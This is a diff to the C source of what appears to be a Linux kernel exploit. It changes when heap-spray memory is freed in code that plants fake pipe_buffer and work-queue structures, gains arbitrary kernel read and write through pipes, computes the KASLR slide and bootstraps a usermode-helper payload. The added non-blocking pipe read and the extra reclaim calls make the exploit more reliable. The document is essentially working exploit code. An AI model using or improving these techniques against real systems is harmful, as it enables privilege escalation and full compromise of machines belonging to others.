@@ -2476,9 +2476,13 @@ static void run_plant(unsigned long long target, int tag, int mode,
         waitpid(T, &st, 0);
     }
     logf("[+] plant%d reaped status=%#x (reaped=%d)\n", tag, st, reaped);
-    /* The erase already fired inside release_task() above, so the payload
-     * page is no longer needed: reclaim the spray memory. */
-    if (mode != 2)
+    /*
+     * The erase already fired inside release_task() above.  Mode 6 leaves
+     * pipe->bufs pointing into this spray page and mode 3 leaves the fake
+     * work/pwq there, so that page must stay alive for the caller; mode 2
+     * uses g_fpool.  The other modes can reclaim the pool here.
+     */
+    if (mode != 2 && mode != 3 && mode != 6)
         drain_spray(0);
     res->A = V + 0x78;
     res->ok = 1;
@@ -2946,12 +2950,14 @@ static int pipe_read_linear(int fd, unsigned long long addr, void *buf,
         {
             if (errno == EINTR)
                 continue;
+            drain_spray(0);
             return -1;
         }
         if (n == 0)
             break;
         got += (size_t)n;
     }
+    drain_spray(0);
     return (int)got;
 }
 
@@ -3248,6 +3254,17 @@ int main(int argc, char **argv)
             *mark = 0x1122334455667788ULL;
         if (pipe(pf) != 0)
             park_forever("pipe() failed");
+        /*
+         * Keep the read end non-blocking: a malformed or freed fake
+         * pipe_buffer must fail a read, not park the process in
+         * pipe_read() forever.
+         */
+        {
+            int fl = fcntl(pf[0], F_GETFL, 0);
+
+            if (fl >= 0)
+                (void)fcntl(pf[0], F_SETFL, fl | O_NONBLOCK);
+        }
         (void)!write(pf[1], "A", 1);
         (void)!read(pf[0], &ch, 1);
         {
@@ -3322,6 +3339,8 @@ int main(int argc, char **argv)
                     rn = read(pf[0], &val, sizeof(val));
                     logf("[+] marker candidate %d read n=%zd val=%#llx\n",
                          k, rn, val);
+                    /* The fake pipe_buffer page is no longer needed. */
+                    drain_spray(0);
                     if (rn == 8 && val == 0x1122334455667788ULL)
                     {
                         verified = pfn;
@@ -3389,6 +3408,8 @@ int main(int argc, char **argv)
                  mark_va, bn, berr, g_pipe_bufs);
             if (bn != (int)sizeof(mark_va))
                 park_forever("umh pipe bufs bootstrap failed");
+            /* pipe->bufs now points at the user page; release the plant pool. */
+            drain_spray(0);
 
             /* All following operations use the user-page fake buffer. */
             sym_phys = KERNEL_PHYS_LOAD + g_slide +
@@ -3683,6 +3704,7 @@ int main(int argc, char **argv)
                  0xaabbccddeeff0011ULL);
             logf(mark != MAP_FAILED && mark[0] == 0xaabbccddeeff0011ULL
                      ? "PIPEWRITE_OK\n" : "PIPEWRITE_BAD\n");
+            drain_spray(0);
             logf("[+] pipewrite done; parking\n");
             for (;;)
                 sleep(3600);
@@ -3706,6 +3728,7 @@ int main(int argc, char **argv)
                 rerr = errno;
             }
             got = rn > 0 ? (size_t)rn : 0;
+            drain_spray(0);
             logf("[+] READADDR addr=%#llx n=%zd errno=%d\n",
                  g_read_addr, rn, rerr);
             for (size_t i = 0; i < got; i += 16)
@@ -3735,6 +3758,7 @@ int main(int argc, char **argv)
             logf("[+] PIPEREAD retry rn=%zd errno=%d val=%#llx\n", rn,
                  rerr, val);
         }
+        drain_spray(0);
         logf(rn == 8 && val == 0x1122334455667788ULL
                  ? "PIPEREAD_OK\n" : "PIPEREAD_BAD\n");
         if (readwq_mode)
